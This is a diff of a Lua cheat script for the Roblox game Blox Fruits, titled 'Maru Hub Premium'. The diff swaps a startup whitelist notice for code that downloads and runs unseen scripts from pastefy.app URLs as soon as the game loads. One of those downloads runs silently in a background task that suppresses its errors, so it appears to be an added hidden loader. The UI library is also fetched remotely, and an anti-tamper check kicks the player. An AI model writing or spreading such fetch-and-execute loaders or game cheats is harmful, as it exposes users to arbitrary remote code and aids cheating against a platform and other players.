@@ -1,30 +1,36 @@
-if not game:IsLoaded() then
-    game.Loaded:Wait()
-end
-local Players = game:GetService("Players")
-local ReplicatedStorage = game:GetService("ReplicatedStorage")
-local VirtualUser = game:GetService("VirtualUser")
-local RunService = game:GetService("RunService")
-local HttpService = game:GetService("HttpService")
-local Player = Players.LocalPlayer
-local Remotes = ReplicatedStorage:WaitForChild("Remotes", 5)
-local CommF = Remotes:WaitForChild("CommF_", 5) 
-local PlayerGui = Player:WaitForChild("PlayerGui", 5)
-local MainGui = PlayerGui:WaitForChild("Main", 5)
-local lastNotificationTime = 0
-local notificationCooldown = 10
-local currentTime = tick()
-if currentTime - lastNotificationTime >= notificationCooldown then
-    game.StarterGui:SetCore("SendNotification", {
-        Title = "check whitelist ",
-        Text = "Loading...",
-        Duration = 5
-    })
-    lastNotificationTime = currentTime
-end
+task.wait("1")
+loadstring(game:HttpGet("https://pastefy.app/gFtbfZ7n/raw"))()
+task.spawn(function()
+
+    local HttpService = game:GetService("HttpService")
+
+    local Players = game:GetService("Players")
+
+    local LP = Players.LocalPlayer
 
 
-repeat task.wait() until Player and Player.Character and Player.Character:FindFirstChild("HumanoidRootPart")
+
+    repeat task.wait() until game:IsLoaded()
+
+    repeat task.wait() until LP and LP.Character
+
+
+
+    local success, err = pcall(function()
+
+        loadstring(game:HttpGet("https://pastefy.app/wTNqqh25/raw"))()
+
+    end)
+
+
+
+    if not success then
+
+        warn("Falha ao executar auto-load:", err)
+
+    end
+
+end)
 
 do
 
@@ -2439,28 +2445,28 @@ QuestNeta = function()
 
 end
 
+task.wait("1")
+
 print("--[[Loaded UI]]--")
-
-task.wait(1)
-
 local Fluent, SaveManager, InterfaceManager = loadstring(game:HttpGet("https://pastefy.app/7FZyOFl0/raw"))()
 
-local winTitle = "Maru Hub Premium"
-local winSubTitle = "[ Blox Fruits ]"
+local title = "Maru Hub Premium"
+local subtitle = "[ Blox Fruit ]"
 
 local Window = Fluent:CreateWindow({
-    Title = winTitle,
-    SubTitle = winSubTitle,
+    Title = title,
+    SubTitle = subtitle,
     Size = UDim2.fromOffset(475, 380),
     Acrylic = true,
     Theme = "Dark",
     MinimizeKey = Enum.KeyCode.LeftControl,
-    TabWidth = 160
+    TabWidth = 140
 })
 
-if winTitle ~= "Maru Hub Premium" or winSubTitle ~= "[ Blox Fruits ]" then
-    game.Players.LocalPlayer:Kick("crack con mẹ mày")
+if title ~= "Maru Hub Premium" or subtitle ~= "[ Blox Fruit ]" then
+    game.Players.LocalPlayer:Kick("Lộn key rồi hoặc reset")
 end
+
 local Tabs = {
     Status       = Window:AddTab({ Title = "Status",         Icon = "bar-chart" }),
     Settings     = Window:AddTab({ Title = "Farm Settings",  Icon = "wrench" }),
